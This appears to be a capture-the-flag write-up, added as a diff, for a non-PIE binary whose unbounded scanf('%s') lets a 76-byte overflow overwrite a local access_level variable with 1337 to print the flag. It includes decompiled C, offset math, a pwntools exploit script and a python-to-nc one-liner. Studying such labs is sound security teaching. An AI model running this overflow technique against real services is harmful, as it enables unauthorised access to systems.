@@ -1,0 +1,170 @@
+# Writeup: Stack Variable Overwrite Challenge
+
+## Challenge Summary
+
+A non-PIE binary with a classic stack buffer overflow in `scanf("%s", buffer)`. The goal is **not** to hijack control flow, but to corrupt a local variable `access_level` so it equals `1337` (`0x539`), which unlocks the flag-printing branch.
+
+---
+
+## Reconnaissance
+
+### Binary properties
+
+- **Non-PIE** — base address fixed at `0x400000` (confirmed by absolute addresses like `main` at `0x4011f6`)
+- **No stack canary** — no `__stack_chk_fail` in the binary, so direct stack overflow is viable
+- **No ASLR to fight** — no address leak stage required
+
+### Decompiled `vuln()`
+
+```c
+void vuln(void) {
+    int access_level = 0;              // RBP-0xc
+    FILE *f;                           // RBP-0x18
+    char buffer[64];                   // RBP-0x58
+    char flag[128];                    // RBP-0xd8
+
+    printf("Enter your username: ");
+    fflush(stdout);
+    scanf("%s", buffer);                // <-- unbounded read
+
+    if (access_level == 0x539) {       // 1337
+        f = fopen("flag.txt", "r");
+        if (f) {
+            fgets(flag, 0x80, f);
+            printf("y0u'v3 g0t 1t ! Fl@g: %s\n", flag);
+            fclose(f);
+        } else {
+            puts("flag.txt missing on server");
+        }
+    } else {
+        puts("Error 404 !");
+    }
+}
+```
+
+### The vulnerability
+
+`scanf("%s", buffer)` has **no width specifier**, so it reads an unbounded number of bytes into a 64-byte buffer — a textbook **CWE-121 stack-based buffer overflow**.
+
+There is no other assignment to `access_level` anywhere in the code. The only way to reach the flag branch is to overflow `buffer` into `access_level`.
+
+---
+
+## Stack Layout Analysis
+
+All offsets relative to `RBP`:
+
+| Variable | Location | Size |
+|---|---|---|
+| `buffer` | `RBP - 0x58` | 64 bytes |
+| `f` | `RBP - 0x18` | 8 bytes |
+| padding | `RBP - 0x10` → `RBP - 0xc` | 4 bytes |
+| `access_level` | `RBP - 0xc` | 4 bytes |
+
+### Offset calculation
+
+Distance from start of `buffer` to start of `access_level`:
+
+```
+0x58 - 0xc = 0x4c = 76 bytes
+```
+
+So the payload structure is:
+
+```
+[ 76 bytes of padding ][ 4-byte little-endian 1337 ]
+```
+
+---
+
+## The Null-Byte Question
+
+`p32(1337)` produces `\x39\x05\x00\x00`, which contains null bytes. Many exploits fail here because some input functions stop at `\x00`.
+
+**`scanf("%s", ...)` does not stop at null bytes.** The C standard defines whitespace via `isspace()`, which covers space, tab, newline, carriage return, vertical tab, and form feed — **not** `\x00`. Therefore `scanf` copies embedded nulls straight into the buffer, and we can inject the raw 4-byte integer in a single line of input.
+
+---
+
+## Exploit
+
+### Payload
+
+```python
+payload = b'A' * 76 + p32(1337)
+```
+
+In raw bytes: 76 `A`s followed by `\x39\x05\x00\x00`.
+
+### pwntools script
+
+```python
+from pwn import *
+
+context.log_level = 'info'
+
+# p = process('./err')
+p = remote('TARGET_HOST', TARGET_PORT)
+
+payload = b'A' * 76 + p32(1337)   # 0x539 little-endian
+
+p.sendlineafter(b'Enter your username: ', payload)
+
+print(p.recvall(timeout=3).decode(errors='replace'))
+```
+
+### Without pwntools
+
+```bash
+python3 -c "import sys; sys.stdout.buffer.write(b'A'*76 + b'\x39\x05\x00\x00' + b'\n')" | nc TARGET_HOST TARGET_PORT
+```
+
+---
+
+## Expected Output
+
+If `flag.txt` exists on the server:
+
+```
+y0u'v3 g0t 1t ! Fl@g: Shaastra{...}
+```
+
+If the file is missing (the binary handles this gracefully):
+
+```
+flag.txt missing on server
+```
+
+If the output is `Error 404 !`, the offset is wrong — the 4-byte value did not land on `access_level`. Verify it is exactly **76 bytes** of padding.
+
+---
+
+## Why This Is Simpler Than a Return-Address Hijack
+
+| Return-address hijack | This challenge |
+|---|---|
+| Must know a code address (PIE/ASLR leak) | No address needed — just a constant |
+| Must control saved `RBP` / return address | `vuln()` returns normally |
+| Stack alignment / ROP chain concerns | None |
+| Payload must avoid bad characters in addresses | Only `'A'` and a fixed 4-byte integer |
+
+We never touch the saved `RBP` or return address, so `vuln()` returns cleanly to `main` after printing the flag.
+
+---
+
+## Key Takeaways
+
+1. **Buffer overflows don't always target control flow.** Corrupting a local variable (an access flag, loop counter, or size field) is often the intended and much simpler path.
+2. **`scanf("%s")` without a width specifier is unbounded.** Always use `%63s` (or `fgets`) in real code.
+3. **Null bytes are not whitespace.** `%s` copies `\x00` fine, which is why binary integer injection works here.
+4. **Non-PIE binaries remove the leak stage.** Here we don't even need addresses — but non-PIE also means any code-address exploit would be trivial.
+5. **Compute offsets from the actual stack layout** (`RBP`-relative distances from disassembly), not by guessing. The `0x58 - 0xc = 76` calculation is the heart of the exploit.
+
+---
+
+## Flag
+
+```
+Shaastra{...}
+```
+
+*(Replace with the actual flag returned by the server.)*
